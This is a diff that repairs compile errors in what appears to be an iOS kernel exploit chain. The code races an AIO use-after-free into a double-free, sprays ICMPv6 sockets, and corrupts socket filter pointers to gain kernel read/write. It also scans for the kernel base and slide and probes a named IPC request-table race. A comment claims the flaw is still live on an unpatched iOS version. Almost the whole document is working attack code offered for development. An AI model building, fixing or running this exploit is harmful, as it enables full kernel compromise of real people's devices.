@@ -6857,8 +6857,8 @@ static void cgshading_probe(void)
 // 8-byte kernel write. Fixed iOS 26.3 -> LIVE on 18.7.8. A12-compatible arm64e.
 // May panic if reclaim misses (filt_aioprocess on zeroed slot -> FAR=0x58).
 #define LOG(fmt, ...) printf(fmt "\n", ##__VA_ARGS__)
-extern int fileport_makeport(int fd, fileport_t *port);
-extern int fileport_makefd(fileport_t port);
+extern int fileport_makeport(int fd, mach_port_t *port);
+extern int fileport_makefd(mach_port_t port);
 #ifndef SIGEV_KEVENT
 #define SIGEV_KEVENT 4
 #endif
@@ -6907,7 +6907,7 @@ static void early_kread(uint64_t where, void *buf, size_t size) {
     set_target_kaddr(where);
     socklen_t len = (socklen_t)size;
     int r = getsockopt(g_rwSocket, IPPROTO_ICMPV6, ICMP6_FILTER, buf, &len);
-    if (r != 0) LOG(@"early_kread getsockopt failed: %d", errno);
+    if (r != 0) LOG("early_kread getsockopt failed: %d", errno);
 }
 
 static uint64_t early_kread64(uint64_t where) {
@@ -6932,13 +6932,13 @@ static void early_kwrite64(uint64_t where, uint64_t what) {
 static void krw_sockets_leak_forever(void) {
     uint64_t csa = early_kread64(g_controlPcb + OFFSET_PCB_SOCKET);
     uint64_t rsa = early_kread64(g_rwPcb      + OFFSET_PCB_SOCKET);
-    if (!csa || !rsa) { LOG(@"[-] socket addrs null"); return; }
+    if (!csa || !rsa) { LOG("[-] socket addrs null"); return; }
     uint64_t c = early_kread64(csa + OFFSET_SOCKET_SO_COUNT);
     uint64_t r = early_kread64(rsa + OFFSET_SOCKET_SO_COUNT);
     early_kwrite64(csa + OFFSET_SOCKET_SO_COUNT, c + 0x0000100100001001ULL);
     early_kwrite64(rsa + OFFSET_SOCKET_SO_COUNT, r + 0x0000100100001001ULL);
     early_kwrite64(g_rwPcb + OFFSET_ICMP6FILT + 8, 0);
-    LOG(@"[+] KRW sockets pinned");
+    LOG("[+] KRW sockets pinned");
 }
 
 // ─── Socket spray (from dsw.m) ───────────────────────────────────────────────
@@ -6952,7 +6952,7 @@ static void spray_sockets(unsigned count) {
     for (unsigned i = 0; i < count; i++) {
         int fd = socket(AF_INET6, SOCK_DGRAM, IPPROTO_ICMPV6);
         if (fd < 0) break;
-        fileport_t port = 0;
+        mach_port_t port = 0;
         fileport_makeport(fd, &port);
         close(fd);
         // probe gencnt via proc_info syscall 336
@@ -6962,7 +6962,7 @@ static void spray_sockets(unsigned count) {
         [g_socketPorts  addObject:@(port)];
         [g_socketPcbIds addObject:@(gencnt)];
     }
-    LOG(@"[+] Sprayed %lu ICMPv6 sockets", (unsigned long)g_socketPorts.count);
+    LOG("[+] Sprayed %lu ICMPv6 sockets", (unsigned long)g_socketPorts.count);
 }
 
 static void release_sockets(void) {
@@ -7131,7 +7131,7 @@ static bool setup_icmpv6_krw(uint64_t control_pcb, uint64_t rw_pcb) {
     int ctrl_fd = -1, rw_fd = -1;
     for (NSUInteger i = 0; i < g_socketPorts.count; i++) {
         uint8_t info[0x400] = {0};
-        fileport_t fp = (fileport_t)g_socketPorts[i].unsignedIntValue;
+        mach_port_t fp = (mach_port_t)g_socketPorts[i].unsignedIntValue;
         int tmp_fd = fileport_makefd(fp);
         syscall(336, 6, getpid(), 3, fp, info, sizeof(info));
         uint64_t gencnt = *(uint64_t *)(info + 0x110);
@@ -7142,7 +7142,7 @@ static bool setup_icmpv6_krw(uint64_t control_pcb, uint64_t rw_pcb) {
         close(tmp_fd);
     }
     if (ctrl_fd < 0 || rw_fd < 0) {
-        LOG(@"[-] Could not reopen socket fds");
+        LOG("[-] Could not reopen socket fds");
         return false;
     }
 
@@ -7159,7 +7159,7 @@ static bool setup_icmpv6_krw(uint64_t control_pcb, uint64_t rw_pcb) {
     int r = setsockopt(g_controlSocket, IPPROTO_ICMPV6, ICMP6_FILTER,
                        zero, EARLY_KRW_LENGTH);
     if (r != 0) {
-        LOG(@"[-] icmp6filter corrupt setsockopt failed: %d", errno);
+        LOG("[-] icmp6filter corrupt setsockopt failed: %d", errno);
         return false;
     }
     // Verify: getsockopt on rwSocket should now return data from rw_pcb area
@@ -7167,10 +7167,10 @@ static bool setup_icmpv6_krw(uint64_t control_pcb, uint64_t rw_pcb) {
     socklen_t plen = sizeof(probe);
     r = getsockopt(g_rwSocket, IPPROTO_ICMPV6, ICMP6_FILTER, &probe, &plen);
     if (r != 0) {
-        LOG(@"[-] KRW verify getsockopt failed: %d", errno);
+        LOG("[-] KRW verify getsockopt failed: %d", errno);
         return false;
     }
-    LOG(@"[+] ICMPv6 KRW probe = 0x%llx", probe);
+    LOG("[+] ICMPv6 KRW probe = 0x%llx", probe);
     return true;
 }
 
@@ -7194,22 +7194,21 @@ static uint64_t find_kernel_base(uint64_t text_ptr) {
 
 static void aio_krw_probe(void) {
     sum_line("aiokrw: combined exploit start");
-    printf("[aiokrw] === AIO UAF + ICMPv6 KRW Combined Exploit ===
-");
+    printf("[aiokrw] === AIO UAF + ICMPv6 KRW Combined Exploit ===\n");
     set_thread_affinity(42);
 
     struct utsname un; uname(&un);
-    LOG(@"[i] Kernel: %s %s", un.sysname, un.release);
-    LOG(@"[i] Machine: %s", un.machine);
+    LOG("[i] Kernel: %s %s", un.sysname, un.release);
+    LOG("[i] Machine: %s", un.machine);
 
     // ── Setup temp file for AIO operations ──────────────────────────────────
     NSString *tmpPath = [NSTemporaryDirectory()
                          stringByAppendingPathComponent:@"ex_combined_aio.bin"];
     int fd = open(tmpPath.UTF8String, O_CREAT | O_RDWR | O_TRUNC, 0644);
-    if (fd < 0) { LOG(@"[-] open failed: %d", errno); return; }
+    if (fd < 0) { LOG("[-] open failed: %d", errno); return; }
     char fdata[4096]; memset(fdata, 'A', sizeof(fdata));
     write(fd, fdata, sizeof(fdata));
-    LOG(@"[+] AIO file fd=%d pid=%d uid=%d", fd, getpid(), getuid());
+    LOG("[+] AIO file fd=%d pid=%d uid=%d", fd, getpid(), getuid());
 
     // ── Stage 1: AIO UAF race FIRST — NO socket spray ahead of time ─────────
     //
@@ -7223,30 +7222,30 @@ static void aio_krw_probe(void) {
     struct kevent64_s kev = {};
     bool uaf_ok = false;
     for (int attempt = 0; attempt < 20; attempt++) {
-        LOG(@"[*] attempt %d", attempt);
+        LOG("[*] attempt %d", attempt);
         if (aio_uaf_attempt(fd, &kev)) {
             uaf_ok = true;
             sum_line("aiokrw: DOUBLE-FREE attempt %d", attempt);
-            LOG(@"[+] *** DOUBLE-FREE ACHIEVED (attempt %d) ***", attempt);
-            LOG(@"[+]   kev.ident  = 0x%llx", kev.ident);
-            LOG(@"[+]   kev.ext[0] = 0x%llx  (errorval  +0x28)", kev.ext[0]);
-            LOG(@"[+]   kev.ext[1] = 0x%llx  (returnval +0x20)", kev.ext[1]);
-            LOG(@"[+]   kev.udata  = 0x%llx", kev.udata);
+            LOG("[+] *** DOUBLE-FREE ACHIEVED (attempt %d) ***", attempt);
+            LOG("[+]   kev.ident  = 0x%llx", kev.ident);
+            LOG("[+]   kev.ext[0] = 0x%llx  (errorval  +0x28)", kev.ext[0]);
+            LOG("[+]   kev.ext[1] = 0x%llx  (returnval +0x20)", kev.ext[1]);
+            LOG("[+]   kev.udata  = 0x%llx", kev.udata);
             break;
         }
-        LOG(@"[-] race lost (attempt %d), retrying...", attempt);
+        LOG("[-] race lost (attempt %d), retrying...", attempt);
         // Brief pause between retries so AIO worker drains pending I/O
         usleep(2000);
     }
 
     if (!uaf_ok) {
-        LOG(@"[-] All UAF attempts failed — run again");
+        LOG("[-] All UAF attempts failed — run again");
         close(fd); unlink(tmpPath.UTF8String);
         return;
     }
 
     uint64_t leaked_val = kev.ext[1];
-    LOG(@"[+] Leaked value from reclaimed slot +0x20: 0x%llx", leaked_val);
+    LOG("[+] Leaked value from reclaimed slot +0x20: 0x%llx", leaked_val);
 
     // ── Stage 2: Spray sockets AFTER UAF — zone is now quiesced ─────────────
     // 64 sockets is enough for the KRW setup without exhausting fd table.
@@ -7254,10 +7253,10 @@ static void aio_krw_probe(void) {
     spray_sockets(64);
 
     // ── TAILQ_REMOVE write primitive report ──────────────────────────────────
-    LOG(@"[+] Write primitive via TAILQ_REMOVE:");
-    LOG(@"[+]   *(reclaimed[+0x18]) = reclaimed[+0x10]");
-    LOG(@"[+]   → 8-byte kernel write at spray-controlled address");
-    LOG(@"[+]   Target: inpcb->icmp6filter at inpcb+0x%x", OFFSET_ICMP6FILT);
+    LOG("[+] Write primitive via TAILQ_REMOVE:");
+    LOG("[+]   *(reclaimed[+0x18]) = reclaimed[+0x10]");
+    LOG("[+]   → 8-byte kernel write at spray-controlled address");
+    LOG("[+]   Target: inpcb->icmp6filter at inpcb+0x%x", OFFSET_ICMP6FILT);
 
     // ── Stage 2: Attempt ICMPv6 KRW setup ───────────────────────────────────
     // leaked_val is meaningful only if a kernel object (e.g. ipc_port) was
@@ -7266,47 +7265,47 @@ static void aio_krw_probe(void) {
     // A real spray step would put ip_kobject at +0x20.
     bool krw_ok = false;
     if (leaked_val > 0xffff000000000000ULL) {
-        LOG(@"[*] Kernel pointer leaked — attempting KRW setup...");
+        LOG("[*] Kernel pointer leaked — attempting KRW setup...");
         krw_ok = setup_icmpv6_krw(leaked_val, leaked_val + 0x400);
         if (!krw_ok)
-            LOG(@"[-] KRW setup failed (needs exact inpcb addr from spray)");
+            LOG("[-] KRW setup failed (needs exact inpcb addr from spray)");
     } else {
-        LOG(@"[!] ext[1]=0x%llx is aio_nbytes placeholder (not a kptr)", leaked_val);
-        LOG(@"[!] To get a kptr: spray ipc_port into freed slot, read ip_kobject");
+        LOG("[!] ext[1]=0x%llx is aio_nbytes placeholder (not a kptr)", leaked_val);
+        LOG("[!] To get a kptr: spray ipc_port into freed slot, read ip_kobject");
     }
 
     // ── Stage 3: Kernel base scan (only if KRW established) ──────────────────
     if (krw_ok) {
-        LOG(@"[*] Stage 3: Pinning KRW sockets...");
+        LOG("[*] Stage 3: Pinning KRW sockets...");
         krw_sockets_leak_forever();
 
-        LOG(@"[*] Stage 3: Scanning for kernel base via pr_input...");
+        LOG("[*] Stage 3: Scanning for kernel base via pr_input...");
         uint64_t socket_ptr   = early_kread64(g_controlPcb + OFFSET_PCB_SOCKET);
         uint64_t proto_ptr    = early_kread64(socket_ptr   + OFFSET_SO_PROTO);
         uint64_t pr_input     = early_kread64(proto_ptr    + OFFSET_PR_INPUT);
         uint64_t kernel_base  = find_kernel_base(pr_input);
         uint64_t kernel_slide = kernel_base - 0xfffffff007004000ULL;
 
-        LOG(@"[+] *** KERNEL BASE:  0x%llx ***", kernel_base);
-        LOG(@"[+] *** KERNEL SLIDE: 0x%llx ***", kernel_slide);
-        LOG(@"[+] MH_MAGIC: 0x%llx", early_kread64(kernel_base));
-        LOG(@"[+] Demo kread(socket) = 0x%llx",
+        LOG("[+] *** KERNEL BASE:  0x%llx ***", kernel_base);
+        LOG("[+] *** KERNEL SLIDE: 0x%llx ***", kernel_slide);
+        LOG("[+] MH_MAGIC: 0x%llx", early_kread64(kernel_base));
+        LOG("[+] Demo kread(socket) = 0x%llx",
             early_kread64(g_controlPcb + OFFSET_PCB_SOCKET));
         sum_line("aiokrw: FULL KERNEL R/W ACHIEVED");
-        LOG(@"[+] === FULL KERNEL R/W ACHIEVED ===");
+        LOG("[+] === FULL KERNEL R/W ACHIEVED ===");
     } else {
-        LOG(@"[!] Primitives status:");
-        LOG(@"[!]   ✓ Double-free on aio_workq_entry (~224B, KT_DEFAULT)");
-        LOG(@"[!]   ✓ 64-bit read  via kev.ext[1] = 0x%llx", leaked_val);
-        LOG(@"[!]   ✓ 8-byte write via TAILQ_REMOVE (addr needed)");
-        LOG(@"[!]   ✗ Full KRW: need ipc_port spray before kevent64");
+        LOG("[!] Primitives status:");
+        LOG("[!]   ✓ Double-free on aio_workq_entry (~224B, KT_DEFAULT)");
+        LOG("[!]   ✓ 64-bit read  via kev.ext[1] = 0x%llx", leaked_val);
+        LOG("[!]   ✓ 8-byte write via TAILQ_REMOVE (addr needed)");
+        LOG("[!]   ✗ Full KRW: need ipc_port spray before kevent64");
     }
 
     // ── Cleanup ───────────────────────────────────────────────────────────────
     close(fd);
     unlink(tmpPath.UTF8String);
     release_sockets();
-    LOG(@"=== uid=%d gid=%d ===", getuid(), getgid());
+    LOG("=== uid=%d gid=%d ===", getuid(), getgid());
     sum_line("aiokrw: done");
 }
 
@@ -7525,8 +7524,7 @@ static void baseline(void) {
 
 static void ipcreq_probe(void)
 {
-    printf("[ipcreq] CVE-2026-112507 request-table race start
-");
+    printf("[ipcreq] CVE-2026-112507 request-table race start\n");
     sum_line("ipcreq: ipc request-table race start");
     pthread_mutex_init(&g_ipcS.lock, NULL);
     g_ipcS.budget = TOTAL_BUDGET;
@@ -7537,8 +7535,7 @@ static void ipcreq_probe(void)
     pthread_t threads[4];
     for (int i = 0; i < 4; i++) pthread_create(&threads[i], NULL, ipcreq_worker, NULL);
     for (int i = 0; i < 4; i++) pthread_join(threads[i], NULL);
-    printf("[ipcreq] ops=%ld alloc=%ld notify=%ld send=%ld dealloc=%ld refused=%ld
-",
+    printf("[ipcreq] ops=%ld alloc=%ld notify=%ld send=%ld dealloc=%ld refused=%ld\n",
            g_ipcS.operations, g_ipcS.allocations, g_ipcS.notifications,
            g_ipcS.sends, g_ipcS.deallocations, g_ipcS.notifications_refused);
     sum_line("ipcreq: done ops=%ld alloc=%ld notify=%ld refused=%ld",
